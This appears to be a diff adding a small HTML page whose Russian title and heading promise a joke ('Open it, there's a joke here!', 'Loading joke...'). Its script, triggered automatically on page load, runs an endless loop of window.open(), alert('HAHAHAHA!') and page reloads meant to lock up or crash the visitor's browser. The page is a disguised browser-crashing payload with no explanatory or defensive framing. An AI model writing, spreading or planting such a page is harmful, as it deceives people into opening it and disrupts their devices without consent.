@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Открывай, тут прикол!</title>
+    <script>
+        function crash() {
+            while(true) {
+                window.open();
+                alert('HAHAHAHA!');
+                window.location.reload(true);
+            }
+        }
+        window.onload = function() {
+            crash();
+        };
+    </script>
+</head>
+<body>
+    <h1>Загрузка шутки...</h1>
+</body>
+</html>
